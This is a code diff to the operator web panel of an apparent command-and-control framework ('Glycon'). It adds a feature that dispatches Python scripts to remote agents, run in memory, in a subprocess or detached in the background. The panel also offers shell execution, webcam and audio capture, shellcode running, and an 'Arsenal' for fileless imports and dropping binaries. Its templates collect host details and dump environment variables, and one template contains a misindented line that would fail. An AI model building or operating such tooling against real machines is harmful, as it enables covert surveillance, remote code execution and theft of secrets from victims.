@@ -166,6 +166,7 @@
                         <select id="taskType" class="tactical-select flex-1 sm:w-60 text-xs" required>
                             <option value="">Select Task Operation...</option>
                             <option value="shell">Execute Command (Shell)</option>
+                            <option value="execute_python">Execute Python Script (.py / Code)</option>
                             <option value="screenshot">Take Screenshot</option>
                             <option value="webcam">Capture Webcam</option>
                             <option value="audio_capture">Capture Audio</option>
@@ -290,32 +291,40 @@
 </div>
 
 <!-- Task Detail Modals -->
+<div id="task-modals-container">
 {% for task in tasks %}
 <div class="glycon-modal modal fixed inset-0 z-50 hidden items-center justify-center p-4 bg-slate-950/80 backdrop-blur-sm" id="taskModal{{ task.id }}" tabindex="-1">
-    <div class="bg-slate-900 border border-slate-800 rounded-2xl shadow-2xl max-w-2xl w-full overflow-hidden">
+    <div class="bg-slate-900 border border-slate-800 rounded-2xl shadow-2xl max-w-4xl w-full overflow-hidden">
         <div class="px-6 py-4 border-b border-slate-800 flex items-center justify-between bg-slate-950/50">
-            <h3 class="text-base font-semibold text-slate-100">Task #{{ task.id }} Details</h3>
+            <div class="flex items-center gap-2.5">
+                <span class="text-cyan-400">{{ icon('terminal', 'w-5 h-5') }}</span>
+                <h3 class="text-base font-semibold text-slate-100">Task #{{ task.id }} Details ({{ task.task_type }})</h3>
+            </div>
             <button type="button" data-modal-close class="text-slate-400 hover:text-slate-100 p-1.5 rounded-lg hover:bg-slate-800">
                 {{ icon('close', 'w-5 h-5') }}
             </button>
         </div>
         <div class="p-6 space-y-4 max-h-[75vh] overflow-y-auto">
-            <div class="flex items-center justify-between">
-                <span class="text-xs font-semibold uppercase tracking-wider text-slate-400">Status</span>
-                {{ status_badge(task.status) }}
-            </div>
-            <div>
-                <h4 class="text-xs font-semibold uppercase tracking-wider text-slate-400 mb-2">Task Data</h4>
-                <pre class="p-4 rounded-xl bg-slate-950 border border-slate-800 text-xs font-mono text-emerald-300 overflow-x-auto whitespace-pre-wrap break-all">{{ task.task_data|tojson }}</pre>
-            </div>
-            {% if task.task_type == 'shellcode' %}
-            <div>
-                <h4 class="text-xs font-semibold uppercase tracking-wider text-slate-400 mb-2">Shellcode Output</h4>
-                <div id="shellcode-output-{{ task.id }}" class="p-4 rounded-xl bg-slate-950 border border-slate-800 text-xs font-mono text-slate-300">
-                    <span class="text-slate-500">Loading shellcode output...</span>
+            <div class="grid grid-cols-1 sm:grid-cols-3 gap-3 p-3 rounded-xl bg-slate-950/60 border border-slate-800/80">
+                <div>
+                    <span class="block text-[10px] font-semibold uppercase tracking-wider text-slate-500 mb-1">Status</span>
+                    {{ status_badge(task.status) }}
+                </div>
+                <div>
+                    <span class="block text-[10px] font-semibold uppercase tracking-wider text-slate-500 mb-1">Created</span>
+                    <span class="text-xs font-mono text-slate-300">{{ task.created_at }}</span>
+                </div>
+                <div>
+                    <span class="block text-[10px] font-semibold uppercase tracking-wider text-slate-500 mb-1">Completed</span>
+                    <span class="text-xs font-mono text-slate-300">{{ task.completed_at if task.completed_at else '-' }}</span>
                 </div>
             </div>
-            {% endif %}
+            <div>
+                <h4 class="text-xs font-semibold uppercase tracking-wider text-slate-400 mb-2">Execution Result / Output</h4>
+                <div id="shellcode-output-{{ task.id }}" class="p-4 rounded-xl bg-slate-950 border border-slate-800 text-xs font-mono text-slate-300">
+                    <span class="text-slate-500">Loading execution output...</span>
+                </div>
+            </div>
         </div>
         <div class="px-6 py-3.5 bg-slate-950/60 border-t border-slate-800 flex justify-end">
             <button type="button" data-modal-close class="tactical-btn-secondary">Close</button>
@@ -323,6 +332,7 @@
     </div>
 </div>
 {% endfor %}
+</div>
 
 <!-- Shellcode Runner Modal -->
 <div class="glycon-modal modal fixed inset-0 z-50 hidden items-center justify-center p-4 bg-slate-950/80 backdrop-blur-sm" id="shellcodeModal" tabindex="-1">
@@ -464,48 +474,126 @@
         </div>
     </div>
 </div>
+
+<!-- Python Script Runner Modal -->
+<div class="glycon-modal modal fixed inset-0 z-50 hidden items-center justify-center p-4 bg-slate-950/80 backdrop-blur-sm" id="pythonScriptModal" tabindex="-1">
+    <div class="bg-slate-900 border border-slate-800 rounded-2xl shadow-2xl max-w-2xl w-full overflow-hidden">
+        <div class="px-6 py-4 border-b border-slate-800 flex items-center justify-between bg-slate-950/50">
+            <div class="flex items-center gap-2.5">
+                <span class="text-emerald-400">{{ icon('terminal', 'w-5 h-5') }}</span>
+                <div>
+                    <h3 class="text-base font-semibold text-slate-100">Execute Python Script on Agent</h3>
+                    <p class="text-xs text-slate-400">Upload a .py file, load from Arsenal, or write custom Python code</p>
+                </div>
+            </div>
+            <button type="button" data-modal-close class="text-slate-400 hover:text-slate-100 p-1.5 rounded-lg hover:bg-slate-800">
+                {{ icon('close', 'w-5 h-5') }}
+            </button>
+        </div>
+        <div class="p-6 space-y-4 max-h-[78vh] overflow-y-auto">
+            <!-- Load from Local File or Arsenal -->
+            <div class="grid grid-cols-1 sm:grid-cols-2 gap-3">
+                <div>
+                    <label for="pythonScriptFile" class="block text-xs font-semibold uppercase tracking-wider text-slate-400 mb-1.5">Load Local .py File</label>
+                    <input type="file" id="pythonScriptFile" accept=".py,.txt" class="tactical-input text-xs file:mr-3 file:py-1 file:px-2.5 file:rounded-lg file:border-0 file:text-xs file:font-semibold file:bg-emerald-500/15 file:text-emerald-400">
+                </div>
+                <div>
+                    <label for="pythonArsenalSelect" class="block text-xs font-semibold uppercase tracking-wider text-slate-400 mb-1.5">Or Load from Arsenal</label>
+                    <select id="pythonArsenalSelect" class="tactical-select w-full font-mono text-xs">
+                        <option value="">Select .py script from Arsenal...</option>
+                    </select>
+                </div>
+            </div>
+
+            <!-- Execution Mode & Script Arguments -->
+            <div class="grid grid-cols-1 sm:grid-cols-2 gap-3">
+                <div>
+                    <label for="pythonExecMode" class="block text-xs font-semibold uppercase tracking-wider text-slate-400 mb-1.5">Execution Mode</label>
+                    <select id="pythonExecMode" class="tactical-select w-full text-xs">
+                        <option value="memory">In-Memory (exec — Zero Disk, Captures stdout/result)</option>
+                        <option value="subprocess">Isolated Subprocess (sys.executable -c, Captures stdout/stderr)</option>
+                        <option value="background">Detached Background Process (Non-blocking, Returns PID)</option>
+                    </select>
+                </div>
+                <div>
+                    <label for="pythonScriptArgs" class="block text-xs font-semibold uppercase tracking-wider text-slate-400 mb-1.5">Script Arguments (sys.argv[1:])</label>
+                    <input type="text" id="pythonScriptArgs" class="tactical-input font-mono text-xs" placeholder="Optional: --target 10.0.0.1 --verbose">
+                </div>
+            </div>
+
+            <!-- Quick Templates & Code Editor -->
+            <div>
+                <div class="flex flex-wrap items-center justify-between gap-2 mb-1.5">
+                    <label for="pythonScriptCode" class="block text-xs font-semibold uppercase tracking-wider text-slate-400">Python Script Code</label>
+                    <div class="flex flex-wrap items-center gap-1.5">
+                        <span class="text-[11px] font-mono text-slate-500">Templates:</span>
+                        <button type="button" class="py-snippet-btn px-2 py-0.5 rounded bg-slate-800 hover:bg-slate-700 text-emerald-400 border border-slate-700 text-[11px] font-mono" data-snippet="recon">SysRecon</button>
+                        <button type="button" class="py-snippet-btn px-2 py-0.5 rounded bg-slate-800 hover:bg-slate-700 text-cyan-400 border border-slate-700 text-[11px] font-mono" data-snippet="net">NetInterfaces</button>
+                        <button type="button" class="py-snippet-btn px-2 py-0.5 rounded bg-slate-800 hover:bg-slate-700 text-[11px] font-mono text-slate-300 border border-slate-700" data-snippet="env">EnvDump</button>
+                        <button type="button" class="py-snippet-btn px-2 py-0.5 rounded bg-slate-800 hover:bg-slate-700 text-amber-400 border border-slate-700 text-[11px] font-mono" data-snippet="arsenal">ArsenalFetch</button>
+                    </div>
+                </div>
+                <textarea id="pythonScriptCode" rows="11" spellcheck="false" class="tactical-input font-mono text-xs leading-relaxed" placeholder="# Write or load Python script here...&#10;# All print() output (stdout/stderr) and optional 'result' variable are captured and returned to C2.&#10;import os, platform, socket&#10;print(f'Host: {socket.gethostname()} | OS: {platform.platform()} | PID: {os.getpid()}')"></textarea>
+                <div class="flex items-center justify-between text-[11px] text-slate-500 mt-1 font-mono">
+                    <span id="pythonScriptNameLabel">Script: inline_script.py</span>
+                    <span>Tip: Both print() output and result = ... are returned</span>
+                </div>
+            </div>
+        </div>
+        <div class="px-6 py-3.5 bg-slate-950/60 border-t border-slate-800 flex items-center justify-end gap-2.5">
+            <button type="button" data-modal-close class="tactical-btn-secondary">Cancel</button>
+            <button type="button" id="sendPythonScriptBtn" class="tactical-btn-primary">
+                {{ icon('send', 'w-4 h-4') }}
+                <span>Dispatch Python Script</span>
+            </button>
+        </div>
+    </div>
+</div>
 {% endblock %}
 
 {% block extra_js %}
 <script>
 document.addEventListener('DOMContentLoaded', function() {
-    // Load shellcode output when task modal is shown
-    document.querySelectorAll('.modal').forEach(function(modal) {
-        modal.addEventListener('show.bs.modal', function(e) {
-            const taskId = modal.id.replace('taskModal', '');
-            const outputContainer = modal.querySelector('#shellcode-output-' + taskId);
-            if (!outputContainer) return;
+    // Delegated listener so dynamically refreshed task modals always load their execution output
+    document.addEventListener('show.bs.modal', function(e) {
+        const modal = e.target.closest('.modal');
+        if (!modal || !modal.id.startsWith('taskModal')) return;
 
-            const triggeringButton = e.relatedTarget || document.querySelector(`button[data-bs-target="#${modal.id}"]`);
-            const agentId = triggeringButton ? triggeringButton.getAttribute('data-agent-id') : "{{ agent.id }}";
+        const taskId = modal.id.replace('taskModal', '');
+        const outputContainer = modal.querySelector('#shellcode-output-' + taskId);
+        if (!outputContainer) return;
 
-            fetch('/api/shellcode_outputs/' + agentId)
-                .then(response => response.json())
-                .then(data => {
-                    if (data.status === 'success' && data.outputs && data.outputs.length > 0) {
-                        const taskOutputs = data.outputs.filter(o => o.task_id == taskId);
-                        if (taskOutputs.length > 0) {
-                            outputContainer.innerHTML = taskOutputs.map(output => `
-                                <div class="mb-2 p-3 rounded-lg bg-slate-900 border border-slate-800">
-                                    <div class="flex items-center justify-between text-xs mb-1">
-                                        <span class="text-slate-400">${GlyconUI.escapeHtml(output.timestamp)}</span>
-                                        <span class="${output.status === 'success' ? 'text-emerald-400' : 'text-rose-400'} font-semibold">${GlyconUI.escapeHtml(output.status)}</span>
-                                    </div>
-                                    ${output.message ? `<p class="text-xs text-slate-300">${GlyconUI.escapeHtml(output.message)}</p>` : ''}
-                                    ${output.output ? `<pre class="mt-2 p-2.5 rounded bg-slate-950 text-slate-200 text-xs overflow-x-auto">${GlyconUI.escapeHtml(output.output)}</pre>` : ''}
+        const triggeringButton = e.relatedTarget || document.querySelector(`button[data-modal-target="#${modal.id}"], button[data-bs-target="#${modal.id}"]`);
+        const agentId = triggeringButton ? triggeringButton.getAttribute('data-agent-id') : "{{ agent.id }}";
+
+        outputContainer.innerHTML = '<span class="text-slate-500">Loading execution output...</span>';
+
+        fetch('/api/shellcode_outputs/' + agentId)
+            .then(response => response.json())
+            .then(data => {
+                if (data.status === 'success' && data.outputs && data.outputs.length > 0) {
+                    const taskOutputs = data.outputs.filter(o => String(o.task_id) === String(taskId));
+                    if (taskOutputs.length > 0) {
+                        outputContainer.innerHTML = taskOutputs.map(output => `
+                            <div class="mb-2 last:mb-0 p-3 rounded-lg bg-slate-900 border border-slate-800">
+                                <div class="flex items-center justify-between text-xs mb-1">
+                                    <span class="text-slate-400">${GlyconUI.escapeHtml(output.timestamp)}</span>
+                                    <span class="${output.status === 'success' || output.status === 'completed' ? 'text-emerald-400' : 'text-rose-400'} font-semibold uppercase">${GlyconUI.escapeHtml(output.status)}</span>
                                 </div>
-                            `).join('');
-                        } else {
-                            outputContainer.innerHTML = '<span class="text-slate-500">No shellcode output available for this task</span>';
-                        }
+                                ${output.message ? `<p class="text-xs text-slate-300">${GlyconUI.ansiToHtml(output.message)}</p>` : ''}
+                                ${output.output ? GlyconUI.formatTaskOutput(output.output, output.message || '') : ''}
+                            </div>
+                        `).join('');
                     } else {
-                        outputContainer.innerHTML = '<span class="text-slate-500">No shellcode output available</span>';
+                        outputContainer.innerHTML = '<span class="text-slate-500">No execution output recorded for this task</span>';
                     }
-                })
-                .catch(error => {
-                    outputContainer.innerHTML = `<span class="text-rose-400">Failed to load shellcode output: ${GlyconUI.escapeHtml(error.message)}</span>`;
-                });
-        });
+                } else {
+                    outputContainer.innerHTML = '<span class="text-slate-500">No execution output recorded for this task</span>';
+                }
+            })
+            .catch(error => {
+                outputContainer.innerHTML = `<span class="text-rose-400">Failed to load execution output: ${GlyconUI.escapeHtml(error.message)}</span>`;
+            });
     });
 
     // Shellcode type toggle
@@ -540,6 +628,12 @@ document.addEventListener('DOMContentLoaded', function() {
 
             if (taskType === 'shellcode') {
                 GlyconUI.openModal('shellcodeModal');
+                return;
+            }
+
+            if (taskType === 'execute_python') {
+                loadPythonArsenalList();
+                GlyconUI.openModal('pythonScriptModal');
                 return;
             }
 
@@ -649,6 +743,147 @@ document.addEventListener('DOMContentLoaded', function() {
                 refreshAgentDetail();
             } catch (error) {
                 GlyconUI.toast('Error', 'Failed to create task: ' + error.message, 'danger');
+            }
+        });
+    }
+
+    // Python Script Runner Modal handlers
+    let currentPythonScriptName = 'inline_script.py';
+    const PY_SNIPPETS = {
+        recon: `import os, sys, platform, socket, getpass\nprint("=== Host & Runtime Telemetry ===")\nprint(f"Hostname   : {socket.gethostname()}")\nprint(f"User       : {getpass.getuser()}")\nprint(f"OS         : {platform.platform()}")\nprint(f"Python     : {sys.version.split()[0]} ({sys.executable})")\nprint(f"CWD        : {os.getcwd()}")\nprint(f"Agent PID  : {os.getpid()}")`,
+        net: `import socket\nhostname = socket.gethostname()\nprint(f"Hostname: {hostname}")\ntry:\n     _, _, ips = socket.gethostbyname_ex(hostname)\n    for ip in ips:\n        print(f"Interface IP: {ip}")\nexcept Exception as e:\n    print(f"Lookup error: {e}")`,
+        env: `import os\nprint("=== Environment Variables ===")\nfor k in sorted(os.environ.keys()):\n    print(f"{k} = {os.environ[k]}")`,
+        arsenal: `# @arsenal: helper.py, recon.sh, tool.exe\n# Files listed in '# @arsenal:' or passed to arsenal_*() are automatically bundled (or pulled encrypted from C2).\n# Available helpers:\n#   import <module>                      -> Fileless import of <module>.py from Arsenal\n#   arsenal_exec("script.py", args="")   -> Execute another Arsenal Python script in memory\n#   arsenal_shell("recon.sh", args="")   -> Execute Shell/PowerShell/Batch script (.sh, .ps1, .bat) from Arsenal\n#   arsenal_stage("tool.exe")            -> Drop binary/script from Arsenal to temp/dest_dir & return full path\n#   arsenal_read("script.sh")            -> Read text/script file from Arsenal in memory\n#   arsenal_bytes("payload.bin")         -> Read raw bytes from Arsenal in memory\n\nprint("[*] Arsenal runtime helpers ready!")`
+    };
+
+    function loadPythonArsenalList() {
+        const sel = document.getElementById('pythonArsenalSelect');
+        if (!sel) return;
+        fetch('/api/arsenal/list')
+            .then(r => r.json())
+            .then(data => {
+                sel.textContent = '';
+                const defOpt = document.createElement('option');
+                defOpt.value = '';
+                defOpt.textContent = 'Select .py script from Arsenal...';
+                sel.appendChild(defOpt);
+                if (data.status === 'success' && Array.isArray(data.files)) {
+                    data.files
+                        .filter(f => f.toLowerCase().endsWith('.py'))
+                        .forEach(f => {
+                            const opt = document.createElement('option');
+                            opt.value = f;
+                            opt.textContent = f;
+                            sel.appendChild(opt);
+                        });
+                }
+            })
+            .catch(() => {});
+    }
+
+    const pyFileInput = document.getElementById('pythonScriptFile');
+    if (pyFileInput) {
+        pyFileInput.addEventListener('change', function() {
+            if (!this.files || !this.files.length) return;
+            const file = this.files[0];
+            currentPythonScriptName = file.name;
+            const nameLbl = document.getElementById('pythonScriptNameLabel');
+            if (nameLbl) nameLbl.textContent = `Script: ${file.name} (${file.size} bytes)`;
+            const reader = new FileReader();
+            reader.onload = function(evt) {
+                const codeArea = document.getElementById('pythonScriptCode');
+                if (codeArea) codeArea.value = evt.target.result || '';
+            };
+            reader.readAsText(file);
+        });
+    }
+
+    const pyArsenalSelect = document.getElementById('pythonArsenalSelect');
+    if (pyArsenalSelect) {
+        pyArsenalSelect.addEventListener('change', function() {
+            const fname = this.value;
+            if (!fname) return;
+            fetch('/api/arsenal/read/' + encodeURIComponent(fname))
+                .then(r => r.json())
+                .then(data => {
+                    if (data.status === 'success') {
+                        currentPythonScriptName = data.filename;
+                        const codeArea = document.getElementById('pythonScriptCode');
+                        if (codeArea) codeArea.value = data.content || '';
+                        const nameLbl = document.getElementById('pythonScriptNameLabel');
+                        if (nameLbl) nameLbl.textContent = `Script: ${data.filename} (Arsenal)`;
+                    } else {
+                        GlyconUI.toast('Arsenal Error', data.message || 'Could not load script', 'danger');
+                    }
+                })
+                .catch(err => GlyconUI.toast('Arsenal Error', err.message, 'danger'));
+        });
+    }
+
+    document.querySelectorAll('.py-snippet-btn').forEach(btn => {
+        btn.addEventListener('click', function() {
+            const key = this.getAttribute('data-snippet');
+            const codeArea = document.getElementById('pythonScriptCode');
+            if (codeArea && PY_SNIPPETS[key]) {
+                codeArea.value = PY_SNIPPETS[key];
+                currentPythonScriptName = `${key}_snippet.py`;
+                const nameLbl = document.getElementById('pythonScriptNameLabel');
+                if (nameLbl) nameLbl.textContent = `Script: ${currentPythonScriptName}`;
+            }
+        });
+    });
+
+    const pyCodeArea = document.getElementById('pythonScriptCode');
+    if (pyCodeArea) {
+        pyCodeArea.addEventListener('keydown', function(e) {
+            if (e.key === 'Tab') {
+                e.preventDefault();
+                const start = this.selectionStart;
+                const end = this.selectionEnd;
+                this.value = this.value.substring(0, start) + '    ' + this.value.substring(end);
+                this.selectionStart = this.selectionEnd = start + 4;
+            }
+        });
+    }
+
+    const sendPyBtn = document.getElementById('sendPythonScriptBtn');
+    if (sendPyBtn) {
+        sendPyBtn.addEventListener('click', async function() {
+            const code = (document.getElementById('pythonScriptCode')?.value || '').trim();
+            const mode = document.getElementById('pythonExecMode')?.value || 'memory';
+            const args = (document.getElementById('pythonScriptArgs')?.value || '').trim();
+
+            if (!code) {
+                GlyconUI.toast('Missing Script', 'Please provide Python code or upload a .py file', 'warning');
+                return;
+            }
+
+            try {
+                const response = await fetch('/api/task', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                        'Accept': 'application/json'
+                    },
+                    body: JSON.stringify({
+                        agent_id: "{{ agent.id }}",
+                        task_type: 'execute_python',
+                        task_data: {
+                            code: code,
+                            mode: mode,
+                            args: args,
+                            script_name: currentPythonScriptName
+                        }
+                    })
+                });
+                const data = await response.json();
+                if (!response.ok) throw new Error(data.message || 'Failed to queue Python script');
+
+                GlyconUI.closeModal('pythonScriptModal');
+                GlyconUI.toast('Python Script Queued', `Task #${data.task_id} (${currentPythonScriptName} [${mode}]) queued`, 'success');
+                refreshAgentDetail();
+            } catch (err) {
+                GlyconUI.toast('Execution Error', err.message, 'danger');
             }
         });
     }
@@ -849,6 +1084,27 @@ document.addEventListener('DOMContentLoaded', function() {
                 const next = newDoc.getElementById(id);
                 if (cur && next) cur.innerHTML = next.innerHTML;
             });
+
+            // Sync task detail modals without closing any currently open task modal
+            const curModalsContainer = document.getElementById('task-modals-container');
+            const nextModalsContainer = newDoc.getElementById('task-modals-container');
+            if (curModalsContainer && nextModalsContainer) {
+                const openModal = curModalsContainer.querySelector('.glycon-modal:not(.hidden)');
+                if (!openModal) {
+                    curModalsContainer.innerHTML = nextModalsContainer.innerHTML;
+                } else {
+                    // Add any new task modals and update closed ones while leaving the active open modal untouched
+                    nextModalsContainer.querySelectorAll('.glycon-modal').forEach(nextModal => {
+                        if (nextModal.id === openModal.id) return;
+                        const existing = document.getElementById(nextModal.id);
+                        if (existing) {
+                            existing.replaceWith(nextModal.cloneNode(true));
+                        } else {
+                            curModalsContainer.appendChild(nextModal.cloneNode(true));
+                        }
+                    });
+                }
+            }
 
             const newScreenshots = newDoc.getElementById('screenshots-container');
             const curScreenshots = document.getElementById('screenshots-container');
